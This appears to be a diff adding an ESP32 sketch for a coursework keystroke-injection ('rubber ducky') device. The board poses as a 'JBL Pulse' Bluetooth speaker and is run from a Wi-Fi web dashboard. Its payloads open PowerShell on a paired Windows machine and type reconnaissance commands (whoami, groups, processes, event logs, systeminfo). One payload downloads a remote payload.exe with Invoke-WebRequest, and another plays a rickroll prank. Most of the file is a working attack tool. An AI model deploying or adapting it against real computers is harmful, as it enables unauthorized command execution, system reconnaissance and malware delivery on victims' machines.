@@ -1,0 +1,370 @@
+// ESP32 BLE Rubber Ducky + Web Dashboard (Auto-Execute Mode)
+// - All attacks execute immediately when triggered
+// - Requires: BleKeyboard library, ESP32 core with WiFi support
+
+#include <BleKeyboard.h>
+#include <WiFi.h>
+#include <WebServer.h>
+
+BleKeyboard bleKeyboard("JBL Pulse", "MyCompany", 100);
+WebServer server(80);
+
+const char* ssid = "RubberDucky";
+const char* password = "12345678";
+
+bool busy = false;
+unsigned long lastExec = 0;
+const unsigned long execCooldown = 8000; // 8s cooldown between triggered actions
+
+// Dashboard HTML - simplified for execute-only mode
+const char* htmlPage = R"rawliteral(
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="utf-8"/>
+    <title>ESP32 Attack Dashboard</title>
+    <style>
+      body { font-family: Arial, Helvetica, sans-serif; padding: 20px; background: #f5f5f5; }
+      .container { max-width: 800px; margin: 0 auto; background: white; padding: 30px; border-radius: 8px; box-shadow: 0 2px 4px rgba(0,0,0,0.1); }
+      h1 { color: #333; }
+      .button-group { margin: 20px 0; padding: 15px; background: #f9f9f9; border-radius: 4px; }
+      .button-group h3 { margin-top: 0; color: #555; }
+      button { margin: 8px; padding: 12px 18px; font-size: 16px; border: none; border-radius: 4px; cursor: pointer; transition: all 0.3s; }
+      button:hover { transform: translateY(-2px); box-shadow: 0 4px 8px rgba(0,0,0,0.2); }
+      .execute { background: #e74c3c; color: white; }
+      #log { margin-top: 16px; padding: 10px; color: green; font-family: monospace; background: #f0f0f0; border-radius: 4px; min-height: 30px; }
+      .warning { color: #e74c3c; font-weight: bold; margin: 15px 0; padding: 10px; background: #fee; border-left: 4px solid #e74c3c; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>ESP32 Rubber Ducky</h1>
+        <div class="warning">For educational purposes only. Always get permission before testing!</div>
+        
+        <div class="button-group">
+            <h3>Rickroll Attack</h3>
+            <button class="execute" onclick="send('rickroll')">Execute Rickroll</button>
+        </div>
+
+        <div class="button-group">
+            <h3>System Information</h3>
+            <button class="execute" onclick="send('sysinfo')">Gather System Info</button>
+        </div>
+
+        <div class="button-group">
+            <h3>File Operations</h3>
+            <button class="execute" onclick="send('mkdir')">Create Directory</button>
+            <button class="execute" onclick="send('writefile')">Write File</button>
+            <button class="execute" onclick="send('listdir')">List Directory</button>
+        </div>
+
+        <div class="button-group">
+            <h3>Download Demo</h3>
+            <button class="execute" onclick="send('download')">Execute Download</button>
+        </div>
+
+        <div id="log"></div>
+    </div>
+
+    <script>
+        async function send(cmd) {
+            try {
+                document.getElementById('log').innerText = 'Executing: ' + cmd + '...';
+                const res = await fetch('/execute?cmd=' + encodeURIComponent(cmd));
+                const text = await res.text();
+                document.getElementById('log').innerText = text;
+            } catch (e) {
+                document.getElementById('log').innerText = 'Request failed: ' + e;
+            }
+        }
+    </script>
+</body>
+</html>
+)rawliteral";
+
+// Demo commands
+String demoMkDir = "mkdir C:\\temp\\ducky_demo";
+String WriteFile = "echo 'ESP32 HID demo' > C:\\temp\\ducky_demo\\proof.txt";
+String DownloadFile = "Invoke-WebRequest -Uri 'http://drive.google.com/uc?export=download&id=1_oOi_kyfHlZaflwlSH629dyaRVWAKDkC' -OutFile 'C:\\temp\\ducky_demo\\payload.exe'";
+String ListDirectory = "Get-ChildItem C:\\temp\\ducky_demo";
+
+// Helper: type text character by character
+void typeSlow(String text, int delayMs = 20) {
+    if (!bleKeyboard.isConnected()) return;
+    for (int i = 0; i < text.length(); i++) {
+        bleKeyboard.write(text[i]);
+        delay(delayMs); 
+    }
+}
+
+// Helper: send ASCII string quickly
+void sendText(const String &s) {
+    if (!bleKeyboard.isConnected()) return;
+    bleKeyboard.print(s.c_str());
+    delay(50);
+}
+
+// Open Powershell via Run dialog (Win) - GUI+R
+void openPowerShell() {
+    if (!bleKeyboard.isConnected()) return;
+    bleKeyboard.press(KEY_LEFT_GUI);
+    bleKeyboard.press('r');
+    delay(50);
+    bleKeyboard.releaseAll();
+    delay(600);
+    sendText("powershell");
+    bleKeyboard.write(KEY_RETURN);
+    delay(1400);
+}
+
+// RICKROLL ATTACK
+void executeRickroll() {
+    if (!bleKeyboard.isConnected()) return;
+
+    Serial.println("Rickroll sequence starting...");
+    
+    bleKeyboard.write(KEY_ESC);
+    delay(50);
+    bleKeyboard.write(KEY_LEFT_GUI);
+    delay(50);
+    
+    typeSlow("chrome");
+    delay(500);
+    bleKeyboard.write(KEY_RETURN);
+    delay(500);
+    bleKeyboard.write(KEY_RETURN);
+    delay(3050);
+    
+    Serial.println("Rick rolling now...");
+    typeSlow("https://www.youtube.com/watch?v=dQw4w9WgXcQ");
+    delay(250);
+    bleKeyboard.write(KEY_RETURN);
+    delay(3000);
+    
+    // Volume up
+    int count = 12;
+    for (int i = 0; i < count; i++) {
+        bleKeyboard.write(KEY_MEDIA_VOLUME_UP);
+        Serial.print("Media Up ");
+        delay(50);
+    }
+    Serial.println();
+    
+    // Play video
+    bleKeyboard.write(' ');
+    
+    delay(5000);
+    
+    // New tab with message
+    bleKeyboard.press(KEY_LEFT_CTRL);
+    bleKeyboard.press('t');
+    delay(50);
+    bleKeyboard.releaseAll();
+    delay(500);
+
+    // Type message
+    typeSlow("data:text/html, <html contenteditable>");
+    delay(250);
+    bleKeyboard.write(KEY_RETURN);
+    delay(500);     
+    bleKeyboard.write(KEY_TAB);
+    delay(250);
+    typeSlow("You've been rickrolled! \n\n- Sent via ESP32 Rubber Ducky");   
+    bleKeyboard.press(KEY_LEFT_CTRL);
+    bleKeyboard.press('+');
+    delay(50);
+    bleKeyboard.releaseAll();
+    Serial.println("Rickroll complete!");
+}
+
+// SYSTEM INFO - Comprehensive information gathering
+void executeSystemInfo() {
+    if (!bleKeyboard.isConnected()) return;
+
+    openPowerShell();
+    
+    // whoami
+    sendText("whoami");
+    bleKeyboard.write(KEY_RETURN);
+    delay(300);
+    
+    // Get user groups
+    sendText("whoami /groups");
+    bleKeyboard.write(KEY_RETURN);
+    delay(300);
+    
+    // Get execution policy
+    sendText("Get-ExecutionPolicy");
+    bleKeyboard.write(KEY_RETURN);
+    delay(300);
+    
+    // Current directory
+    sendText("pwd");
+    bleKeyboard.write(KEY_RETURN);
+    delay(300);
+    
+    // Running processes
+    sendText("Get-Process | Select-Object -First 10");
+    bleKeyboard.write(KEY_RETURN);
+    delay(300);
+    
+    // Event log (last 5 system events)
+    sendText("Get-EventLog -LogName System -Newest 5");
+    bleKeyboard.write(KEY_RETURN);
+    delay(300);
+    
+    // System info
+    sendText("systeminfo | findstr /C:'OS Name' /C:'OS Version'");
+    bleKeyboard.write(KEY_RETURN);
+    delay(300);
+    
+    Serial.println("System info commands executed");
+}
+
+// CREATE DIRECTORY
+void executeMkDir() {
+    if (!bleKeyboard.isConnected()) return;
+
+    openPowerShell();
+    
+    sendText(demoMkDir);
+    bleKeyboard.write(KEY_RETURN);
+    delay(200);
+    
+    Serial.println("Directory created");
+}
+
+// WRITE FILE
+void executeWriteFile() {
+    if (!bleKeyboard.isConnected()) return;
+
+    openPowerShell();
+
+    sendText(WriteFile);
+    bleKeyboard.write(KEY_RETURN);
+    delay(200);
+    
+    Serial.println("File written");
+}
+
+// LIST DIRECTORY
+void executeListDir() {
+    if (!bleKeyboard.isConnected()) return;
+
+    openPowerShell();
+    
+    sendText(ListDirectory);
+    bleKeyboard.write(KEY_RETURN);
+    delay(200);
+    
+    Serial.println("Directory listed");
+}
+
+// DOWNLOAD FILE
+void executeDownloadCommand() {
+    if (!bleKeyboard.isConnected()) return;
+
+    openPowerShell();
+
+    sendText(DownloadFile);
+    bleKeyboard.write(KEY_RETURN);
+    delay(3000);
+    
+    sendText(ListDirectory);
+    bleKeyboard.write(KEY_RETURN);
+    
+    Serial.println("Download demo executed");
+}
+
+// Webserver handlers
+void handleRoot() {
+    server.send(200, "text/html", htmlPage);
+}
+
+void handleExecute() {
+    if (busy) {
+        server.send(200, "text/plain", "Busy. Please wait...");
+        return;
+    }
+    if (!server.hasArg("cmd")) {
+        server.send(400, "text/plain", "Missing cmd parameter");
+        return;
+    }
+    
+    String cmd = server.arg("cmd");
+
+    // Cooldown check
+    unsigned long now = millis();
+    if (now - lastExec < execCooldown) {
+        server.send(200, "text/plain", "Cooldown active. Wait a moment...");
+        return;
+    }
+    
+    busy = true;
+    lastExec = now;
+
+    String result = "Executing: " + cmd;
+    server.send(200, "text/plain", result);
+
+    delay(200);
+
+    // Execute the command
+    if (cmd == "rickroll") {
+        executeRickroll();
+    } else if (cmd == "sysinfo") {
+        executeSystemInfo();
+    } else if (cmd == "mkdir") {
+        executeMkDir();
+    } else if (cmd == "writefile") {
+        executeWriteFile();
+    } else if (cmd == "listdir") {
+        executeListDir();
+    } else if (cmd == "download") {
+        executeDownloadCommand();
+    } else {
+        Serial.println("Unknown command: " + cmd);
+    }
+}
+
+// Serves a safe text file
+void handleDownloadFile() {
+    const char* payload = "This is a harmless demo payload served by the ESP32.\nESP32 RubberDucky Demo - CPRE 437\n";
+    server.send(200, "text/plain", payload);
+}
+
+void setup() {
+    Serial.begin(115200);
+    delay(1000);
+    Serial.println("===================================");
+    Serial.println("  ESP32 RubberDucky Demo Starting  ");
+    Serial.println("===================================");
+
+    bleKeyboard.begin();
+    Serial.println("BLE Keyboard started");
+
+    WiFi.softAP(ssid, password);
+    IPAddress IP = WiFi.softAPIP();
+    Serial.print("WiFi AP Started - SSID: ");
+    Serial.println(ssid);
+    Serial.print("Dashboard URL: http://");
+    Serial.println(IP);
+
+    server.on("/", handleRoot);
+    server.on("/execute", handleExecute);
+    server.on("/download", handleDownloadFile);
+    server.begin();
+    Serial.println("Web server started");
+    Serial.println("===================================");
+    Serial.println("Ready! Connect to dashboard to begin.");
+}
+
+void loop() {
+    server.handleClient();
+
+    // Release busy flag after cooldown
+    if (busy && (millis() - lastExec > execCooldown)) {
+        busy = false;
+    }
+
+    delay(10);
+}
